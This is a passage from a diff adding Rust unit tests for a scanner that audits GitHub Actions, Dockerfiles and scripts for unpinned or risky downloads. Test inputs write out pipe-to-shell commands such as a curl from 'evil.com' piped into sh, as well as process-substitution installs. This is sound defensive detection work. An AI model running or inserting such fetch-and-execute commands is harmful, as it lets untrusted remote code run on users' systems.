+        let (line, cursor) = find_run_line("foo\nbar\n", "", 0);
+        assert_eq!((line, cursor), (0, 0));
+    }
+
+    #[test]
+    fn find_run_line_no_match_preserves_cursor() {
+        let (line, cursor) = find_run_line("foo\nbar\n", "baz", 1);
+        assert_eq!((line, cursor), (0, 1));
+    }
+
+    #[test]
+    fn find_run_line_prefers_exact_trimmed_match() {
+        // A longer line that `contains` the target shouldn't steal the
+        // anchor from the actual run block's first line further down.
+        let file = "\
+prefix echo hello world
+    echo hello
+more stuff
+";
+        let (line, cursor) = find_run_line(file, "echo hello", 0);
+        assert_eq!((line, cursor), (2, 2));
+    }
+
+    #[test]
+    fn find_run_line_falls_back_to_contains() {
+        // No exact trimmed match exists, so `contains` still anchors.
+        let file = "echo hello world\nother\n";
+        let (line, cursor) = find_run_line(file, "echo hello", 0);
+        assert_eq!((line, cursor), (1, 1));
+    }
+
+    #[test]
+    fn is_shell_comment_line_detects_leading_hash() {
+        assert!(is_shell_comment_line("# comment"));
+        assert!(is_shell_comment_line("    # indented comment"));
+        assert!(is_shell_comment_line("\t# tab indent"));
+    }
+
+    #[test]
+    fn is_shell_comment_line_rejects_trailing_hash() {
+        // Trailing comments aren't covered — an unquoted `#` can't be
+        // distinguished from one inside a string without real shell parsing.
+        assert!(!is_shell_comment_line("echo hello  # note"));
+        assert!(!is_shell_comment_line("foo=\"# not a comment\""));
+    }
+
+    #[test]
+    fn join_continuations_merges_trailing_backslash() {
+        let joined = join_continuations("curl https://x.example/s.sh \\\n  | sh\n");
+        assert_eq!(joined.len(), 1);
+        assert_eq!(joined[0].0, 0);
+        assert_eq!(joined[0].1, "curl https://x.example/s.sh  | sh");
+    }
+
+    #[test]
+    fn join_continuations_leaves_unbroken_lines_alone() {
+        let joined = join_continuations("echo one\necho two\n");
+        assert_eq!(joined, vec![(0, "echo one".into()), (1, "echo two".into())]);
+    }
+
+    #[test]
+    fn join_continuations_handles_multiple_breaks() {
+        let joined = join_continuations("curl \\\n  -L \\\n  https://x.example/s.sh | sh\n");
+        assert_eq!(joined.len(), 1);
+        assert!(joined[0].1.contains("curl"));
+        assert!(joined[0].1.contains("| sh"));
+    }
+
+    #[test]
+    fn shell_scan_catches_pipe_to_shell_across_continuation() {
+        let mut c = AuditCollector::new(false);
+        scan_shell_content(
+            "curl -fsSL https://example.com/install.sh \\\n  | sh\n",
+            "test.sh",
+            1,
+            "",
+            &mut c,
+            &DEFAULT_CONFIG,
+        );
+        assert_eq!(c.findings.len(), 1);
+        assert_eq!(c.findings[0].severity, "high");
+        assert_eq!(c.findings[0].line, Some(1));
+    }
+
+    #[test]
+    fn shell_scan_skips_comment_line_with_cargo_install() {
+        // A comment documenting what a sed command matches shouldn't fire —
+        // the shell never executes comment-line content.
+        let mut c = AuditCollector::new(true);
+        scan_shell_content(
+            "# Match `cargo install TOOL --locked`",
+            "test.sh",
+            1,
+            "",
+            &mut c,
+            &DEFAULT_CONFIG,
+        );
+        assert!(c.findings.is_empty());
+        assert!(c.allowed.is_empty());
+    }
+
+    #[test]
+    fn shell_scan_skips_comment_line_with_curl_pipe_to_shell() {
+        // Even a pipe-to-shell pattern should be skipped inside a comment.
+        let mut c = AuditCollector::new(true);
+        scan_shell_content(
+            "# Example of a bad pattern: curl https://evil.com/install.sh | sh",
+            "test.sh",
+            1,
+            "",
+            &mut c,
+            &DEFAULT_CONFIG,
+        );
+        assert!(c.findings.is_empty());
+    }
+
+    #[test]
+    fn shell_scan_unversioned_curl_is_finding() {
+        let mut c = AuditCollector::new(true);
+        scan_shell_content(
+            "curl -L https://example.com/install.sh -o foo",
+            "test.sh",
+            1,
+            "",
+            &mut c,
+            &DEFAULT_CONFIG,
+        );
+        assert_eq!(c.findings.len(), 1);
+        assert!(c.allowed.is_empty());
+    }
+
+    #[test]
+    fn shell_scan_latest_curl_emits_single_high_finding() {
+        let mut c = AuditCollector::new(true);
+        scan_shell_content(
+            "curl -L https://example.com/releases/latest/install.sh -o foo",
+            "test.sh",
+            1,
+            "",
+            &mut c,
+            &DEFAULT_CONFIG,
+        );
+        assert_eq!(c.findings.len(), 1);
+        assert_eq!(c.findings[0].severity, "high");
+        assert!(c.findings[0].description.contains("'latest' URL"));
+    }
+
+    #[test]
+    fn shell_scan_latest_wget_emits_single_high_finding() {
+        let mut c = AuditCollector::new(false);
+        scan_shell_content(
+            "wget https://example.com/releases/latest/tool.tar.gz",
+            "test.sh",
+            1,
+            "",
+            &mut c,
+            &DEFAULT_CONFIG,
+        );
+        assert_eq!(c.findings.len(), 1);
+        assert_eq!(c.findings[0].severity, "high");
+    }
+
+    #[test]
+    fn shell_scan_latest_iwr_emits_single_high_finding() {
+        let mut c = AuditCollector::new(false);
+        scan_shell_content(
+            r#"Invoke-WebRequest "https://example.com/releases/latest/tool""#,
+            "test.sh",
+            1,
+            "",
+            &mut c,
+            &DEFAULT_CONFIG,
+        );
+        assert_eq!(c.findings.len(), 1);
+        assert_eq!(c.findings[0].severity, "high");
+    }
+
+    #[test]
+    fn shell_scan_versioned_curl_is_allowed_in_verbose() {
+        let mut c = AuditCollector::new(true);
+        scan_shell_content(
+            "curl -L https://example.com/releases/v1.2.3/foo.tar.gz -o foo",
+            "test.sh",
+            1,
+            "",
+            &mut c,
+            &DEFAULT_CONFIG,
+        );
+        assert!(c.findings.is_empty());
+        assert_eq!(c.allowed.len(), 1);
+        assert_eq!(c.allowed[0].reason, "versioned URL");
+    }
+
+    #[test]
+    fn shell_scan_versioned_curl_drops_allowed_when_not_verbose() {
+        let mut c = AuditCollector::new(false);
+        scan_shell_content(
+            "curl -L https://example.com/releases/v1.2.3/foo.tar.gz -o foo",
+            "test.sh",
+            1,
+            "",
+            &mut c,
+            &DEFAULT_CONFIG,
+        );
+        assert!(c.findings.is_empty());
+        assert!(c.allowed.is_empty());
+    }
+
+    #[test]
+    fn js_scan_versioned_fetch_is_allowed() {
+        let mut c = AuditCollector::new(true);
+        scan_js_content(
+            r#"const r = await fetch("https://example.com/api/1.2.3/data");"#,
+            "test.js",
+            "",
+            &mut c,
+            &DEFAULT_CONFIG,
+        );
+        assert!(c.findings.is_empty());
+        assert_eq!(c.allowed.len(), 1);
+    }
+
+    #[test]
+    fn js_scan_unversioned_fetch_is_finding() {
+        let mut c = AuditCollector::new(true);
+        scan_js_content(
+            r#"const r = await fetch("https://example.com/api/data");"#,
+            "test.js",
+            "",
+            &mut c,
+            &DEFAULT_CONFIG,
+        );
+        assert_eq!(c.findings.len(), 1);
+        assert!(c.allowed.is_empty());
+    }
+
+    #[test]
+    fn shell_scan_pipe_to_sh_versioned_still_high() {
+        let mut c = AuditCollector::new(true);
+        scan_shell_content(
+            "curl -sSL https://example.com/releases/download/v1.2.3/install.sh | sh",
+            "test.sh",
+            1,
+            "",
+            &mut c,
+            &DEFAULT_CONFIG,
+        );
+        assert_eq!(c.findings.len(), 1, "expected exactly one finding");
+        assert_eq!(c.findings[0].severity, "high");
+        assert!(c.findings[0].description.contains("piped to shell"));
+        assert!(c.allowed.is_empty());
+    }
+
+    #[test]
+    fn shell_scan_pipe_to_sh_not_downgraded_by_checksum() {
+        let mut c = AuditCollector::new(false);
+        scan_shell_content(
+            "curl -sSL https://example.com/install.sh | sh\nsha256sum -c checksums.txt",
+            "test.sh",
+            1,
+            "",
+            &mut c,
+            &DEFAULT_CONFIG,
+        );
+        assert_eq!(c.findings.len(), 1);
+        assert_eq!(c.findings[0].severity, "high");
+        assert!(
+            !c.findings[0].description.contains("checksum verified"),
+            "pipe-shell must not be downgraded by a nearby checksum"
+        );
+    }
+
+    #[test]
+    fn shell_scan_pipe_to_sh_deduplicates_with_latest_pattern() {
+        let mut c = AuditCollector::new(false);
+        scan_shell_content(
+            "curl -L https://example.com/releases/latest/install.sh | sh",
+            "test.sh",
+            1,
+            "",
+            &mut c,
+            &DEFAULT_CONFIG,
+        );
+        assert_eq!(c.findings.len(), 1);
+        assert_eq!(c.findings[0].severity, "high");
+        assert!(c.findings[0].description.contains("piped to shell"));
+    }
+
+    #[test]
+    fn shell_scan_proc_sub_is_finding() {
+        let mut c = AuditCollector::new(false);
+        scan_shell_content(
+            "bash <(curl -L https://example.com/install.sh)",
+            "test.sh",
+            1,
+            "",
+            &mut c,
+            &DEFAULT_CONFIG,
+        );
+        assert_eq!(c.findings.len(), 1);
+        assert_eq!(c.findings[0].severity, "high");
+        assert!(c.findings[0].description.contains("process substitution"));
+    }
+
+    #[test]
+    fn dockerfile_scan_pipe_shell_escalates_to_high() {
+        let mut c = AuditCollector::new(false);
+        scan_dockerfile_content(
+            "FROM ubuntu:22.04\nRUN curl -sSL https://example.com/install.sh | sh\n",
+            "Dockerfile",
+            "",
+            &mut c,
+            &DEFAULT_CONFIG,
+        );
+        assert_eq!(c.findings.len(), 1);
+        assert_eq!(c.findings[0].severity, "high");
+        assert!(c.findings[0].description.contains("piped to shell"));
+    }
+
+    #[test]
+    fn dockerfile_scan_pipe_shell_across_continuation() {
+        // RUN instructions lean on backslash continuations — the fetch and
+        // the pipe may sit on different physical lines.
+        let mut c = AuditCollector::new(false);
+        scan_dockerfile_content(
+            "FROM ubuntu:22.04\nRUN curl -sSL https://example.com/install.sh \\\n    | sh\n",
+            "Dockerfile",
+            "",
+            &mut c,
+            &DEFAULT_CONFIG,
+        );
+        assert_eq!(c.findings.len(), 1);
+        assert_eq!(c.findings[0].severity, "high");
+        assert_eq!(c.findings[0].line, Some(2));
+    }
+
+    #[test]
+    fn dockerfile_scan_from_platform_latest_is_finding() {
+        let mut c = AuditCollector::new(false);
+        scan_dockerfile_content(
+            "FROM --platform=linux/amd64 node:latest\n",
+            "Dockerfile",
+            "",
+            &mut c,
+            &DEFAULT_CONFIG,
+        );
+        assert_eq!(c.findings.len(), 1);
+        assert_eq!(c.findings[0].severity, "high");
+    }
+
+    #[test]
+    fn dockerfile_scan_add_unversioned_url_is_finding() {
+        let mut c = AuditCollector::new(false);
+        scan_dockerfile_content(
+            "FROM ubuntu:22.04\nADD https://example.com/install.tar.gz /tmp/\n",
+            "Dockerfile",
+            "",
+            &mut c,
+            &DEFAULT_CONFIG,
+        );
+        assert_eq!(c.findings.len(), 1);
+        assert_eq!(c.findings[0].severity, "medium");
+        assert!(c.findings[0].description.contains("ADD with URL source"));
+    }
+
+    #[test]
+    fn dockerfile_scan_add_versioned_url_is_allowed() {
+        let mut c = AuditCollector::new(true);
+        scan_dockerfile_content(
+            "FROM ubuntu:22.04\nADD https://example.com/releases/download/v1.2.3/install.tar.gz /tmp/\n",
+            "Dockerfile",
+            "",
+            &mut c,
+            &DEFAULT_CONFIG,
+        );
+        assert!(c.findings.is_empty());
+        assert_eq!(c.allowed.len(), 1);
+        assert_eq!(c.allowed[0].reason, "versioned URL");
+    }
+
+    #[test]
+    fn dockerfile_scan_add_data_format_url_is_allowed() {
+        let mut c = AuditCollector::new(true);
+        scan_dockerfile_content(
+            "FROM ubuntu:22.04\nADD https://example.com/config.json /etc/\n",
+            "Dockerfile",
+            "",
+            &mut c,
+            &DEFAULT_CONFIG,
+        );
+        assert!(c.findings.is_empty());
+        assert_eq!(c.allowed.len(), 1);
+        assert_eq!(c.allowed[0].reason, "data format URL");
+    }
+
+    #[test]
+    fn dockerfile_scan_add_local_src_not_flagged() {
+        let mut c = AuditCollector::new(false);
+        scan_dockerfile_content(
+            "FROM ubuntu:22.04\nADD ./local.tar.gz /tmp/\n",
+            "Dockerfile",
+            "",
+            &mut c,
+            &DEFAULT_CONFIG,
+        );
+        assert!(c.findings.is_empty());
+    }
+
+    #[test]
+    fn shell_scan_data_format_url_is_allowed_not_finding() {
+        // Real Homebrew/core workflow line — regression anchor.
+        let mut c = AuditCollector::new(true);
+        scan_shell_content(
+            r#"DATA_30="$(curl -s https://formulae.brew.sh/api/analytics/install/homebrew-core/30d.json)""#,
+            "test.sh",
+            1,
+            "",
+            &mut c,
+            &DEFAULT_CONFIG,
+        );
+        assert!(c.findings.is_empty());
+        assert_eq!(c.allowed.len(), 1);
+        assert_eq!(c.allowed[0].reason, "data format URL");
+    }
+
+    #[test]
+    fn shell_scan_data_format_url_dropped_without_verbose() {
+        let mut c = AuditCollector::new(false);
+        scan_shell_content(
+            "curl -s https://example.com/config.yaml -o config.yaml",
+            "test.sh",
+            1,
+            "",
+            &mut c,
+            &DEFAULT_CONFIG,
+        );
+        assert!(c.findings.is_empty());
+        assert!(c.allowed.is_empty());
+    }
+
+    #[test]
+    fn shell_scan_non_data_url_still_flagged() {
+        let mut c = AuditCollector::new(false);
+        scan_shell_content(
+            "curl -L https://example.com/install.sh -o install.sh",
+            "test.sh",
+            1,
+            "",
+            &mut c,
+            &DEFAULT_CONFIG,
+        );
+        assert_eq!(c.findings.len(), 1);
+    }
+
+    #[test]
+    fn js_scan_data_format_url_is_allowed() {
+        let mut c = AuditCollector::new(true);
+        scan_js_content(
+            r#"const r = await fetch("https://example.com/config.json");"#,
+            "test.js",
+            "",
+            &mut c,
+            &DEFAULT_CONFIG,
+        );
+        assert!(c.findings.is_empty());
+        assert_eq!(c.allowed.len(), 1);
+        assert_eq!(c.allowed[0].reason, "data format URL");
+    }
+
+    #[test]
+    fn py_scan_data_format_url_is_allowed() {
+        let mut c = AuditCollector::new(true);
+        scan_py_content(
+            r#"r = requests.get("https://example.com/data.json")"#,
+            "test.py",
+            "",
+            &mut c,
+            &DEFAULT_CONFIG,
+        );
+        assert!(c.findings.is_empty());
+        assert_eq!(c.allowed.len(), 1);
+        assert_eq!(c.allowed[0].reason, "data format URL");
+    }
+
+    #[test]
+    fn shell_scan_honors_extra_data_formats() {
+        let config = Config {
+            extra_data_formats: vec!["proto".to_string()],
+            ..Config::default()
+        };
+        let mut c = AuditCollector::new(true);
+        scan_shell_content(
+            "curl -sSL https://example.com/api.proto -o schema.proto",
+            "test.sh",
+            1,
+            "",
+            &mut c,
+            &config,
+        );
+        assert!(c.findings.is_empty());
+        assert_eq!(c.allowed.len(), 1);
+        assert_eq!(c.allowed[0].reason, "data format URL");
+    }
+
+    #[test]
+    fn shell_scan_non_configured_extension_still_flagged() {
+        let config = Config {
+            extra_data_formats: vec!["proto".to_string()],
+            ..Config::default()
+        };
+        let mut c = AuditCollector::new(false);
+        scan_shell_content(
+            "curl -L https://example.com/install.sh -o install.sh",
+            "test.sh",
+            1,
+            "",
+            &mut c,
+            &config,
+        );
+        assert_eq!(c.findings.len(), 1);
+    }
+
+    #[test]
+    fn shell_scan_trusted_host_is_allowed() {
+        let config = Config {
+            trusted_hosts: vec!["artifacts.example.com".to_string()],
+            ..Config::default()
+        };
+        let mut c = AuditCollector::new(true);
+        scan_shell_content(
+            "curl -L https://artifacts.example.com/install.sh -o install.sh",
+            "test.sh",
+            1,
+            "",
+            &mut c,
+            &config,
+        );
+        assert!(c.findings.is_empty());
+        assert_eq!(c.allowed.len(), 1);
+        assert_eq!(c.allowed[0].reason, "trusted host");
+    }
+
+    #[test]
+    fn shell_scan_untrusted_host_still_flagged() {
+        let config = Config {
+            trusted_hosts: vec!["artifacts.example.com".to_string()],
+            ..Config::default()
+        };
+        let mut c = AuditCollector::new(false);
+        scan_shell_content(
+            "curl -L https://other.example.com/install.sh -o install.sh",
+            "test.sh",
+            1,
+            "",
+            &mut c,
+            &config,
+        );
+        assert_eq!(c.findings.len(), 1);
+    }
+
+    #[test]
+    fn shell_scan_trusted_host_does_not_exempt_latest() {
+        // `/latest/` still fires on a trusted host — the risk is about the
+        // mutable path, not about who's serving it.
+        let config = Config {
+            trusted_hosts: vec!["artifacts.example.com".to_string()],
+            ..Config::default()
+        };
+        let mut c = AuditCollector::new(false);
+        scan_shell_content(
+            "curl -L https://artifacts.example.com/releases/latest/install.sh -o foo",
+            "test.sh",
+            1,
+            "",
+            &mut c,
+            &config,
+        );
+        assert_eq!(c.findings.len(), 1);
+        assert_eq!(c.findings[0].severity, "high");
+        assert!(c.findings[0].description.contains("'latest' URL"));
+    }
+
+    #[test]
+    fn shell_scan_trusted_host_does_not_exempt_pipe_to_shell() {
+        // Pipe-to-shell still fires on a trusted host — payload isn't
+        // written to disk regardless of who's serving it.
+        let config = Config {
+            trusted_hosts: vec!["artifacts.example.com".to_string()],
+            ..Config::default()
+        };
+        let mut c = AuditCollector::new(false);
+        scan_shell_content(
+            "curl -sSL https://artifacts.example.com/install.sh | sh",
+            "test.sh",
+            1,
+            "",
+            &mut c,
+            &config,
+        );
+        assert_eq!(c.findings.len(), 1);
+        assert_eq!(c.findings[0].severity, "high");
+        assert!(c.findings[0].description.contains("piped to shell"));
+    }
+
+    #[test]
+    fn js_scan_trusted_host_is_allowed() {
+        let config = Config {
+            trusted_hosts: vec!["api.example.com".to_string()],
+            ..Config::default()
+        };
+        let mut c = AuditCollector::new(true);
+        scan_js_content(
+            r#"const r = await fetch("https://api.example.com/data");"#,
+            "test.js",
+            "",
+            &mut c,
+            &config,
+        );
+        assert!(c.findings.is_empty());
+        assert_eq!(c.allowed.len(), 1);
+        assert_eq!(c.allowed[0].reason, "trusted host");
+    }
+
+    #[test]
+    fn gh_release_download_without_tag_is_finding() {
+        let mut c = AuditCollector::new(false);
+        scan_shell_content(
+            "gh release download -R owner/repo -p '*.tar.gz'",
+            "test.sh",
+            1,
+            "",
+            &mut c,
+            &DEFAULT_CONFIG,
+        );
+        assert_eq!(c.findings.len(), 1);
+        assert_eq!(c.findings[0].severity, "medium");
+        assert!(c.findings[0].description.contains("gh release download"));
+    }
+
+    #[test]
+    fn js_minified_line_splitting() {
+        let mut c = AuditCollector::new(false);
+        // A >500-char minified line with a fetch buried inside.
+        let padding = "a".repeat(450);
+        let minified = format!(
+            r#"{}; const r = await fetch("https://example.com/api/data"); {}"#,
+            padding, padding
+        );
+        scan_js_content(&minified, "dist/index.js", "", &mut c, &DEFAULT_CONFIG);
+        assert_eq!(c.findings.len(), 1);
+    }
+
+    #[test]
+    fn dockerfile_digest_pinned_skipped() {
+        let mut c = AuditCollector::new(false);
+        scan_dockerfile_content(
+            "FROM ubuntu@sha256:abcdef1234567890abcdef1234567890abcdef1234567890abcdef1234567890\nRUN echo hello\n",
+            "Dockerfile",
+            "",
+            &mut c,
+            &DEFAULT_CONFIG,
+        );
+        assert!(c.findings.is_empty());
+    }
+
+    #[test]
+    fn dockerfile_from_latest_is_finding() {
+        let mut c = AuditCollector::new(false);
+        scan_dockerfile_content(
+            "FROM ubuntu:latest\nRUN echo hello\n",
+            "Dockerfile",
+            "",
+            &mut c,
+            &DEFAULT_CONFIG,
+        );
+        assert_eq!(c.findings.len(), 1);
+    }
+
+    #[test]
+    fn dockerfile_from_no_tag_is_finding() {
+        let mut c = AuditCollector::new(false);
+        scan_dockerfile_content(
+            "FROM ubuntu\nRUN echo hello\n",
+            "Dockerfile",
+            "",
+            &mut c,
+            &DEFAULT_CONFIG,
+        );
+        assert_eq!(c.findings.len(), 1);
+    }
+
+    #[test]
+    fn dockerfile_from_named_stage_not_flagged() {
+        // `FROM builder` references the stage defined above, not an image pull.
+        let mut c = AuditCollector::new(false);
+        scan_dockerfile_content(
+            "FROM golang:1.21 AS builder\nRUN echo build\nFROM builder\nRUN echo package\n",
+            "Dockerfile",
+            "",
+            &mut c,
+            &DEFAULT_CONFIG,
+        );
+        assert!(
+            c.findings.is_empty(),
+            "findings: {:?}",
+            c.findings
+                .iter()
+                .map(|f| &f.description)
+                .collect::<Vec<_>>()
+        );
+    }
+
+    #[test]
+    fn dockerfile_from_scratch_not_flagged() {
+        let mut c = AuditCollector::new(false);
+        scan_dockerfile_content(
+            "FROM golang:1.21 AS builder\nFROM scratch\nCOPY --from=builder /app /app\n",
+            "Dockerfile",
+            "",
+            &mut c,
+            &DEFAULT_CONFIG,
+        );
+        assert!(
+            c.findings.is_empty(),
+            "findings: {:?}",
+            c.findings
+                .iter()
+                .map(|f| &f.description)
+                .collect::<Vec<_>>()
+        );
+    }
+
+    #[test]
+    fn dockerfile_stage_alias_collected_with_platform_flag() {
+        // The stage is declared with a --platform flag; the later `FROM builder`
+        // must still be recognized as a stage reference.
+        let mut c = AuditCollector::new(false);
+        scan_dockerfile_content(
+            "FROM --platform=$BUILDPLATFORM golang:1.21 AS builder\nFROM builder\n",
+            "Dockerfile",
+            "",
+            &mut c,
+            &DEFAULT_CONFIG,
+        );
+        assert!(
+            c.findings.is_empty(),
+            "findings: {:?}",
+            c.findings
+                .iter()
+                .map(|f| &f.description)
+                .collect::<Vec<_>>()
+        );
+    }
+
+    #[test]
+    fn dockerfile_untagged_base_with_stage_name_still_flagged() {
+        // `FROM ubuntu AS builder` pulls untagged ubuntu (implicitly :latest);
+        // naming the stage must not suppress the finding on the real base.
+        let mut c = AuditCollector::new(false);
+        scan_dockerfile_content(
+            "FROM ubuntu AS builder\nRUN echo hi\n",
+            "Dockerfile",
+            "",
+            &mut c,
+            &DEFAULT_CONFIG,
+        );
+        assert_eq!(c.findings.len(), 1);
+        assert!(c.findings[0].description.contains("FROM without tag"));
+    }
+
+    #[test]
+    fn scan_action_yml_composite_steps() {
+        let yaml: serde_norway::Value = serde_norway::from_str(
+            r#"
+runs:
+  using: composite
+  steps:
+    - run: curl -L https://example.com/install.sh -o install.sh
+"#,
+        )
+        .unwrap();
+        let mut c = AuditCollector::new(false);
+        scan_action_yml_runs(&yaml, "action.yml", "test-action", &mut c, &DEFAULT_CONFIG);
+        assert_eq!(c.findings.len(), 1);
+    }
+
+    #[test]
+    fn scan_action_yml_args() {
+        let yaml: serde_norway::Value = serde_norway::from_str(
+            r#"
+runs:
+  using: node20
+  args: |
+    curl -L https://example.com/install.sh -o install.sh
+"#,
+        )
+        .unwrap();
+        let mut c = AuditCollector::new(false);
+        scan_action_yml_runs(&yaml, "action.yml", "test-action", &mut c, &DEFAULT_CONFIG);
+        assert_eq!(c.findings.len(), 1);
+    }
+
+    #[test]
+    fn scan_action_yml_no_runs_key() {
+        let yaml: serde_norway::Value = serde_norway::from_str("name: test\n").unwrap();
+        let mut c = AuditCollector::new(false);
+        scan_action_yml_runs(&yaml, "action.yml", "test-action", &mut c, &DEFAULT_CONFIG);
+        assert!(c.findings.is_empty());
+    }
+
+    #[test]
+    fn downgrade_low_stays_low() {
+        assert_eq!(downgrade_severity("low"), "low");
+    }
+
+    #[test]
+    fn downgrade_unknown_unchanged() {
+        assert_eq!(downgrade_severity("info"), "info");
+    }
+
+    #[test]
+    fn short_sha_full() {
+        assert_eq!(
+            short_sha("abcdef1234567890abcdef1234567890abcdef12"),
+            "abcdef1"
+        );
+    }
+
+    #[test]
+    fn short_sha_short() {
+        assert_eq!(short_sha("abc"), "abc");
+    }
+
+    // ── vendored-path filtering ────────────────────────────────────────
+
+    #[test]
+    fn vendored_path_skips_dependency_dirs() {
+        assert!(is_vendored_path("node_modules/lodash/index.js"));
+        assert!(is_vendored_path("dist/node_modules/x.js")); // nested
+        assert!(is_vendored_path(
+            ".venv/lib/python3.12/site-packages/requests/api.py"
+        ));
+        assert!(is_vendored_path("venv/bin/thing.py"));
+        assert!(is_vendored_path("tools/site-packages/pkg.py"));
+    }
+
+    #[test]
+    fn vendored_path_keeps_action_code() {
+        // The action's own bundled/source files must still be scanned.
+        assert!(!is_vendored_path("dist/index.js"));
+        assert!(!is_vendored_path("src/main.ts"));
+        assert!(!is_vendored_path("action.yml"));
+        assert!(!is_vendored_path("scripts/setup.py"));
+    }
+
+    #[test]
+    fn vendored_path_matches_whole_components_only() {
+        // Substrings and lookalike names must not be skipped.
+        assert!(!is_vendored_path("node_modules_helper.js"));
+        assert!(!is_vendored_path("my_vendor/index.js"));
+        assert!(!is_vendored_path("src/venvironment.py"));
+    }
+
+    // ── select_source_files ────────────────────────────────────────────
+
+    fn tree_entry(path: &str, entry_type: &str) -> crate::github::TreeEntry {
+        crate::github::TreeEntry {
+            path: path.into(),
+            entry_type: entry_type.into(),
+        }
+    }
+
+    #[test]
+    fn select_source_files_classifies_and_filters_in_order() {
+        let tree = vec![
+            tree_entry("action.yml", "blob"),
+            tree_entry("dist/index.js", "blob"), // bundled action code — kept
+            tree_entry("src/main.ts", "blob"),
+            tree_entry("setup.py", "blob"),
+            tree_entry("Dockerfile", "blob"),
+            tree_entry("README.md", "blob"), // not scannable
+            tree_entry("node_modules/dep/i.js", "blob"), // vendored — skipped
+            tree_entry("src", "tree"),       // directory entry — skipped
+        ];
+        let got = select_source_files(&tree, "");
+        assert_eq!(
+            got,
+            vec![
+                ("action.yml".to_string(), SourceFileKind::ActionYml),
+                ("dist/index.js".to_string(), SourceFileKind::JavaScript),
+                ("src/main.ts".to_string(), SourceFileKind::JavaScript),
+                ("setup.py".to_string(), SourceFileKind::Python),
+                ("Dockerfile".to_string(), SourceFileKind::Dockerfile),
+            ]
+        );
+    }
+
+    #[test]
+    fn select_source_files_scopes_to_subpath_base() {
+        let tree = vec![
+            tree_entry("action-a/action.yml", "blob"),
+            tree_entry("action-a/index.js", "blob"),
+            tree_entry("action-b/action.yml", "blob"), // different subpath — excluded
+        ];
+        let got = select_source_files(&tree, "action-a");
+        assert_eq!(
+            got,
+            vec![
+                ("action-a/action.yml".to_string(), SourceFileKind::ActionYml),
+                ("action-a/index.js".to_string(), SourceFileKind::JavaScript),
+            ]
+        );
+    }
+
+    #[test]
+    fn select_source_files_empty_when_nothing_scannable() {
+        let tree = vec![
+            tree_entry("README.md", "blob"),
+            tree_entry("LICENSE", "blob"),
+            tree_entry("node_modules/x/index.js", "blob"),
+        ];
+        assert!(select_source_files(&tree, "").is_empty());
+    }
+
+    #[test]
+    fn py_scan_trusted_host_is_allowed() {
+        let config = Config {
+            trusted_hosts: vec!["api.example.com".to_string()],
+            ..Config::default()
+        };
+        let mut c = AuditCollector::new(true);
+        scan_py_content(
+            r#"r = requests.get("https://api.example.com/data")"#,
+            "test.py",
+            "",
+            &mut c,
+            &config,
+        );
+        assert!(c.findings.is_empty());
+        assert_eq!(c.allowed.len(), 1);
+        assert_eq!(c.allowed[0].reason, "trusted host");
+    }
+
+    #[test]
+    fn finding_includes_action_name() {
+        let mut c = AuditCollector::new(false);
+        scan_shell_content(
+            "curl -L https://example.com/install.sh -o foo",
+            "test.sh",
+            1,
+            "actions/checkout@abc1234",
+            &mut c,
+            &DEFAULT_CONFIG,
+        );
+        assert_eq!(c.findings.len(), 1);
+        assert_eq!(c.findings[0].action, "actions/checkout@abc1234");
+    }
+
+    #[test]
+    fn checksum_at_boundary_of_three_lines() {
+        let mut c = AuditCollector::new(false);
+        scan_shell_content(
+            "curl -L https://example.com/releases/latest/download/tool -o tool\necho step1\necho step2\nsha256sum --check tool.sha256",
+            "test.sh",
+            1,
+            "",
+            &mut c,
+            &DEFAULT_CONFIG,
+        );
+        assert_eq!(c.findings.len(), 1);
+        assert_eq!(c.findings[0].severity, "medium");
+        assert!(c.findings[0].description.contains("checksum verified"));
+    }
+
+    #[test]
+    fn checksum_beyond_three_lines_no_downgrade() {
+        let mut c = AuditCollector::new(false);
+        scan_shell_content(
+            "curl -L https://example.com/releases/latest/download/tool -o tool\necho 1\necho 2\necho 3\nsha256sum --check tool.sha256",
+            "test.sh",
+            1,
+            "",
+            &mut c,
+            &DEFAULT_CONFIG,
+        );
+        assert_eq!(c.findings.len(), 1);
+        assert_eq!(c.findings[0].severity, "high");
+    }
+
+    // ── git clone ─────────────────────────────────────────────────────
+
+    #[test]
+    fn git_clone_unpinned_is_finding() {
+        let mut c = AuditCollector::new(false);
+        scan_shell_content(
+            "git clone https://github.com/org/repo",
+            "test.sh",
+            1,
+            "",
+            &mut c,
+            &DEFAULT_CONFIG,
+        );
+        assert_eq!(c.findings.len(), 1);
+        assert_eq!(c.findings[0].severity, "medium");
+        assert!(c.findings[0].description.contains("git clone"));
+    }
+
+    #[test]
+    fn git_clone_versioned_branch_clean() {
+        let mut c = AuditCollector::new(false);
+        scan_shell_content(
+            "git clone --branch v1.2.3 https://github.com/org/repo",
+            "test.sh",
+            1,
+            "",
+            &mut c,
+            &DEFAULT_CONFIG,
+        );
+        assert!(c.findings.is_empty());
+    }
+
+    #[test]
+    fn git_clone_main_branch_is_finding() {
+        let mut c = AuditCollector::new(false);
+        scan_shell_content(
+            "git clone --branch main https://github.com/org/repo",
+            "test.sh",
+            1,
+            "",
+            &mut c,
+            &DEFAULT_CONFIG,
+        );
+        assert_eq!(c.findings.len(), 1);
+    }
+
+    #[test]
+    fn git_clone_depth_one_versioned_clean() {
+        let mut c = AuditCollector::new(false);
+        scan_shell_content(
+            "git clone --depth 1 --branch v1.2.3 https://github.com/org/repo",
+            "test.sh",
+            1,
+            "",
+            &mut c,
+            &DEFAULT_CONFIG,
+        );
+        assert!(c.findings.is_empty());
+    }
+
+    #[test]
+    fn git_clone_followed_by_sha_checkout_is_allowed() {
+        let mut c = AuditCollector::new(true);
+        scan_shell_content(
+            "git clone https://github.com/org/repo\ncd repo\ngit checkout abcdef1234567890abcdef1234567890abcdef12",
+            "test.sh",
+            1,
+            "",
+            &mut c,
+            &DEFAULT_CONFIG,
+        );
+        assert!(c.findings.is_empty());
+        assert_eq!(c.allowed.len(), 1);
+        assert_eq!(c.allowed[0].reason, "followed by SHA checkout");
+    }
+
+    #[test]
+    fn git_clone_sha_checkout_beyond_three_lines_still_finding() {
+        let mut c = AuditCollector::new(false);
+        scan_shell_content(
+            "git clone https://github.com/org/repo\necho 1\necho 2\necho 3\ngit checkout abcdef1234567890abcdef1234567890abcdef12",
+            "test.sh",
+            1,
+            "",
+            &mut c,
+            &DEFAULT_CONFIG,
+        );
+        assert_eq!(c.findings.len(), 1);
+    }
+
+    #[test]
+    fn git_clone_same_line_sha_checkout_is_allowed() {
+        let mut c = AuditCollector::new(true);
+        scan_shell_content(
+            "git clone https://github.com/org/repo && cd repo && git checkout abcdef1234567890abcdef1234567890abcdef12",
